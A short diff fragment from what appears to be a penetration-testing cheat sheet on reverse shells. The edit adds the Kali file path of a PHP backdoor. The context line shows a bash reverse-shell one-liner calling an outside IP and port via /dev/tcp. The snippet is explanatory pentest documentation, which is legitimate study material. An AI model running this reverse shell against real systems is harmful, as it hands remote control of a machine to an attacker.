@@ -45,7 +45,7 @@ bash -i >& /dev/tcp/192.0.2.231/5445 0>&1
 
 ### PHP reverse shells
 
-On Kali systems, you can find a simple PHP reverse shell with the following contents:
+On Kali systems, you can find a simple PHP reverse shell with the following contents at /usr/share/webshells/php/simple-backdoor.php:
 
 ```php
 <!-- Simple PHP backdoor by DK (http://michaeldaw.org) -->
